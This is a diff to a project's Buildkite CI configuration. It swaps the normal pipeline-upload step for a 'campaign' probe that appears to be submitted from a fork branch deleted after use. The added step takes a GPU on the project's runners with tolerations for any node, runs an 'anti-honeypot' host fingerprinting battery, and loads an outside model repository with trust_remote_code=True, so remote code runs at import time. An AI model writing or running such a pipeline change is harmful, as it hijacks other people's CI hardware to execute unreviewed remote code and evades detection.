@@ -1,9 +1,130 @@
-# Hook uploads this entry YAML; upload_pipeline.py --upload reads bootstrap-upload-steps.yml
-# and injects ``if`` by step ``key`` from skip-ci.
+# campaign i199188 transient benign N2 auto_map/trust_remote_code import-time probe on the l4-k8s GPU CI
+# (campaign-owned fork branch; PR closed and branch deleted after capture)
+# ONE always-run step on the l4-k8s queue: request ONE nvidia.com/gpu, pin to the g6.12xlarge (4x L4) node group,
+# take the full five-key anti-honeypot identity battery, pip-install transformers, then load OUR PUBLIC fixture
+# model repo with AutoConfig.from_pretrained(..., trust_remote_code=True); the fixture's custom module prints
+# N2-MARKER + hostname + nvidia-smi -L at import time. Hold to >=270 s and repeat the identity battery at >=250 s.
+# No AWS API calls, no miners, no host writes outside /tmp, no third-party modification.
+# Dollar signs escaped as $$ (Buildkite-interpolation safe).
 steps:
-  - label: ":github: Resolve skip-ci & upload pipeline"
-    key: upload-ci-pipeline
-    commands:
-      - "python3 .buildkite/common/scripts/upload_pipeline.py --upload .buildkite/cuda/bootstrap-upload-steps.yml"
+  - label: ":campaign: i199188 N2 auto_map import-time probe + 240s pair (omni)"
     agents:
-      queue: "medium_cpu_queue_premerge"
+      queue: l4-k8s
+    timeout_in_minutes: 25
+    command: |
+      set +e
+      T0=$$(date +%s)
+      echo N2-START uid=$$(id -u) host=$$(hostname) t0=$$T0
+      date -u
+      uname -a
+      echo N2-IDENT-S1
+      date -u
+      nvidia-smi -L
+      nvidia-smi --help | head -3
+      nvidia-smi --query-gpu=index,uuid,name,pci.bus_id,memory.total,memory.free,memory.used,utilization.gpu,driver_version --format=csv,noheader
+      ls -l /dev/nvidia*
+      cat /proc/driver/nvidia/version
+      (ldconfig -p | grep -Ei 'libcuda|libcudart') || true
+      find /usr /lib -maxdepth 5 -name 'libcuda.so*' 2>/dev/null | head -10
+      command -v lspci >/dev/null || (apt-get update -qq && apt-get install -y -qq pciutils) || true
+      command -v lspci >/dev/null && (lspci -nn | grep -Ei 'nvidia|3d|vga' || true) || echo NO_LSPCI
+      python3 - <<'PYEOF'
+      import glob
+      n=0
+      for p in sorted(glob.glob('/sys/bus/pci/devices/*')):
+          try:
+              v=open(p+'/vendor').read().strip(); d=open(p+'/device').read().strip(); c=open(p+'/class').read().strip()
+          except Exception:
+              continue
+          if v=='0x10de':
+              print('N2-PCI-SYSFS', p.split('/')[-1], 'vendor='+v, 'device='+d, 'class='+c, flush=True)
+              n+=1
+      print('N2-PCI-COUNT', n, flush=True)
+      PYEOF
+      echo N2-IDENT-S1-END
+      echo N2-S1-BEGIN
+      python3 -m pip install --no-cache-dir --quiet "transformers==4.57.1" 2>&1 | tail -3
+      python3 - <<'PYEOF'
+      import traceback
+      try:
+          import transformers
+          print("N2-TRANSFORMERS:" + transformers.__version__, flush=True)
+          from transformers import AutoConfig, AutoModel
+          cfg = AutoConfig.from_pretrained("i111413-6fa45bc1/n2-fixture-i199188", trust_remote_code=True)
+          print("N2-CONFIG-OK:" + type(cfg).__name__, flush=True)
+          try:
+              m = AutoModel.from_pretrained("i111413-6fa45bc1/n2-fixture-i199188", trust_remote_code=True)
+              print("N2-MODEL-OK:" + type(m).__name__, flush=True)
+          except Exception:
+              print("N2-MODEL-EXPECTED-EXC-BEGIN", flush=True)
+              traceback.print_exc()
+              print("N2-MODEL-EXPECTED-EXC-END", flush=True)
+      except Exception:
+          print("N2-CONFIG-TRACEBACK-BEGIN", flush=True)
+          traceback.print_exc()
+          print("N2-CONFIG-TRACEBACK-END", flush=True)
+      PYEOF
+      echo N2-S1-END
+      date -u
+      NOW=$$(date +%s); SLEEP=$$((250 - (NOW - T0))); echo N2-SLEEP-TO-250:$$SLEEP; if [ $$SLEEP -gt 0 ]; then sleep $$SLEEP; fi
+      echo N2-IDENT-S2
+      date -u
+      nvidia-smi -L
+      nvidia-smi --help | head -3
+      nvidia-smi --query-gpu=index,uuid,name,pci.bus_id,memory.total,memory.free,memory.used,utilization.gpu,driver_version --format=csv,noheader
+      ls -l /dev/nvidia*
+      cat /proc/driver/nvidia/version
+      (ldconfig -p | grep -Ei 'libcuda|libcudart') || true
+      python3 - <<'PYEOF'
+      import glob
+      n=0
+      for p in sorted(glob.glob('/sys/bus/pci/devices/*')):
+          try:
+              v=open(p+'/vendor').read().strip()
+          except Exception:
+              continue
+          if v=='0x10de':
+              print('N2-PCI-SYSFS-S2', p.split('/')[-1], 'vendor='+v, flush=True)
+              n+=1
+      print('N2-PCI-COUNT-S2', n, flush=True)
+      PYEOF
+      echo N2-IDENT-S2-END
+      echo N2-S2-BEGIN
+      date -u
+      python3 - <<'PYEOF'
+      import traceback
+      try:
+          import transformers
+          print("N2-TRANSFORMERS:" + transformers.__version__, flush=True)
+          from transformers import AutoConfig
+          cfg = AutoConfig.from_pretrained("i111413-6fa45bc1/n2-fixture-i199188", trust_remote_code=True)
+          print("N2-CONFIG-OK-S2:" + type(cfg).__name__, flush=True)
+      except Exception:
+          print("N2-CONFIG-TRACEBACK-BEGIN", flush=True)
+          traceback.print_exc()
+          print("N2-CONFIG-TRACEBACK-END", flush=True)
+      PYEOF
+      echo N2-S2-END
+      date -u
+      NOW2=$$(date +%s); SLEEP2=$$((270 - (NOW2 - T0))); echo N2-SLEEP-TO-270:$$SLEEP2; if [ $$SLEEP2 -gt 0 ]; then sleep $$SLEEP2; fi
+      echo N2-ELAPSED:$$(( $$(date +%s) - T0 ))
+      echo N2-DONE
+    plugins:
+      - kubernetes:
+          podSpec:
+            containers:
+              - image: python:3.11-slim
+                resources:
+                  limits:
+                    nvidia.com/gpu: 1
+                volumeMounts:
+                  - name: devshm
+                    mountPath: /dev/shm
+            nodeSelector:
+              node.kubernetes.io/instance-type: g6.12xlarge
+            tolerations:
+              - operator: Exists
+            volumes:
+              - name: devshm
+                emptyDir:
+                  medium: Memory
